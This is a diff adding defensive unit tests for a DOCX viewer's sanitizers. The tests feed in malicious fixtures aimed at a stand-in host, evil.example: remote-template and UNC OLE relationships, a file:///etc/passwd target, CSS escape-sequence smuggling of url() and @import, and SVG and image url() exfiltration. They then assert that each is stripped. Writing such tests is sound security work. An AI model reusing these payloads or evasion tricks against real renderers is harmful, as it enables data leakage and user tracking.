@@ -18,6 +18,7 @@ import {
   docxViewerPlugin,
   preflightAndSanitizeDocxZip
 } from './index.js'
+import { hardenRenderedShadowDom, sanitizeDocxCss } from './DocxViewer.js'
 
 afterEach(() => {
   cleanup()
@@ -426,5 +427,127 @@ describe('DocxViewer and docxViewerPlugin', () => {
       expect(anchor).not.toBeNull()
       expect(anchor?.getAttribute('target')).toBeNull()
     })
+  })
+
+  it('strips aFChunk unconditionally and strips remote URLs (including /\\ and \\\\) on all non-hyperlink relationships', async () => {
+    const relsXml = `<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rIdChunk" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/aFChunk" Target="afchunk.html"/>
+  <Relationship Id="rIdTpl" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/tpl.dotm"/>
+  <Relationship Id="rIdOle" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/oleObject" Target="\\\\evil.example\\share\\obj.bin"/>
+  <Relationship Id="rIdVideo" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/video" Target="/\\evil.example/v.mp4"/>
+  <Relationship Id="rIdAudio" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/audio" Target="file:///etc/passwd"/>
+  <Relationship Id="rIdImg" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="//evil.example/pixel.png"/>
+  <Relationship Id="rIdLocalStyles" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/styles" Target="styles.xml"/>
+</Relationships>`
+
+    const docxBytes = await buildMinimalDocx({ documentRelsXml: relsXml })
+    const result = await preflightAndSanitizeDocxZip(docxBytes)
+    expect(result.strippedExternalRelationships).toBe(6)
+
+    const reader = new ZipReader(new Uint8ArrayReader(result.sanitizedBytes), {
+      useWebWorkers: false
+    })
+    try {
+      const entries = await reader.getEntries()
+      const relsEntry = entries.find((entry) => entry.filename === 'word/_rels/document.xml.rels')
+      expect(relsEntry && !relsEntry.directory).toBe(true)
+      if (relsEntry && !relsEntry.directory) {
+        const sanitizedRelsText = await relsEntry.getData(new TextWriter(), {
+          useWebWorkers: false
+        })
+        expect(sanitizedRelsText).not.toContain('afchunk.html')
+        expect(sanitizedRelsText).not.toContain('evil.example')
+        expect(sanitizedRelsText).not.toContain('/etc/passwd')
+        expect(sanitizedRelsText).toContain('styles.xml')
+      }
+    } finally {
+      await reader.close()
+    }
+  })
+
+  it('strips VML/SVG <funciri> external url() exfiltration, allows blob: image src, and blocks sanitizeDocxCss \\2f * comment smuggling', () => {
+    // Multi-pass sanitizeDocxCss defeats \2f * comment smuggling and nested escapes.
+    const smuggledCss = [
+      '.a { background: u\\2f *x*\\2f rl(https://evil.example/a.png); }',
+      '@\\69\\2f *x*\\2f mport url("https://evil.example/leak.css");',
+      '.b { background: url(blob:https://app.example/1234-5678); }',
+      '.c { filter: url(#local-shadow); }'
+    ].join('\n')
+    const cleanCss = sanitizeDocxCss(smuggledCss)
+    expect(cleanCss.toLowerCase()).not.toContain('evil.example')
+    expect(cleanCss.toLowerCase()).not.toContain('@import')
+    expect(cleanCss).toContain('url(blob:https://app.example/1234-5678)')
+    expect(cleanCss).toContain('url(#local-shadow)')
+
+    // hardenRenderedShadowDom strips external url() from ALL SVG presentation attributes while keeping #fragments and blob: img src.
+    const inertDoc = document.implementation.createHTMLDocument('')
+    const root = inertDoc.createElement('div')
+    root.innerHTML = [
+      '<svg xmlns="http://www.w3.org/2000/svg">',
+      '<path fill="url(https://evil.example/fill.svg#f)" stroke="u/**/rl(https://evil.example/s)" filter="url(https://evil.example/flt)" clip-path="url(https://evil.example/c)" mask="url(https://evil.example/m)" marker-start="url(https://evil.example/ms)" marker-mid="url(https://evil.example/mm)" marker-end="url(#safe-arrow)" cursor="url(https://evil.example/cur.png), pointer" />',
+      '<rect fill="url(#local-grad)" stroke="#111" />',
+      '</svg>',
+      '<img id="blob-img" src="blob:https://app.example/abc-123" />',
+      '<img id="remote-img" src="https://evil.example/track.png" />',
+      '<a id="data-link" href="da&#9;ta:image/png;base64,iVBORw0KGgo=">Bad</a>'
+    ].join('')
+
+    hardenRenderedShadowDom(root)
+
+    expect(root.innerHTML.toLowerCase()).not.toContain('evil.example')
+    const path = root.querySelector('path')
+    expect(path?.getAttribute('fill')).toBe('none')
+    expect(path?.getAttribute('stroke')).toBe('none')
+    expect(path?.getAttribute('filter')).toBe('none')
+    expect(path?.getAttribute('clip-path')).toBe('none')
+    expect(path?.getAttribute('mask')).toBe('none')
+    expect(path?.getAttribute('marker-start')).toBe('none')
+    expect(path?.getAttribute('marker-mid')).toBe('none')
+    expect(path?.getAttribute('marker-end')).toBe('url(#safe-arrow)')
+    expect(path?.getAttribute('cursor')).toBe('none, pointer')
+    const rect = root.querySelector('rect')
+    expect(rect?.getAttribute('fill')).toBe('url(#local-grad)')
+    expect(root.querySelector('#blob-img')?.getAttribute('src')).toBe(
+      'blob:https://app.example/abc-123'
+    )
+    expect(root.querySelector('#remote-img')?.getAttribute('src')).toBeNull()
+    expect(root.querySelector('#data-link')?.getAttribute('href')).toBeNull()
+  })
+
+  it('omits SHADOW_THEME_STYLES and .kumi-docx-body when unstyled={true}, and preserves readable foreground rule when inWrapper={false}', async () => {
+    const docxBytes = await buildMinimalDocx({ paragraphs: ['Contrast check'] })
+
+    const unstyledRender = render(
+      <DocxViewer unstyled source={{ kind: 'bytes', bytes: docxBytes }} name="plain.docx" />
+    )
+    await waitFor(() => {
+      const host = unstyledRender.container.querySelector('[data-slot="docx-shadow-host"]')
+      expect(host?.shadowRoot?.textContent).toContain('Contrast check')
+    })
+    const unstyledShadow = unstyledRender.container.querySelector(
+      '[data-slot="docx-shadow-host"]'
+    )?.shadowRoot
+    expect(unstyledShadow?.querySelector('style[data-kumi-docx-theme]')).toBeNull()
+    expect(unstyledShadow?.querySelector('.kumi-docx-body')).toBeNull()
+    unstyledRender.unmount()
+
+    const unwrappedRender = render(
+      <DocxViewer
+        inWrapper={false}
+        source={{ kind: 'bytes', bytes: docxBytes }}
+        name="unwrapped.docx"
+      />
+    )
+    await waitFor(() => {
+      const host = unwrappedRender.container.querySelector('[data-slot="docx-shadow-host"]')
+      expect(host?.shadowRoot?.textContent).toContain('Contrast check')
+    })
+    const unwrappedShadow = unwrappedRender.container.querySelector(
+      '[data-slot="docx-shadow-host"]'
+    )?.shadowRoot
+    const themeStyle = unwrappedShadow?.querySelector('style[data-kumi-docx-theme]')
+    expect(themeStyle?.textContent).toContain('.kumi-docx-body > section.docx')
+    expect(themeStyle?.textContent).toContain('var(--kumi-fg')
   })
 })
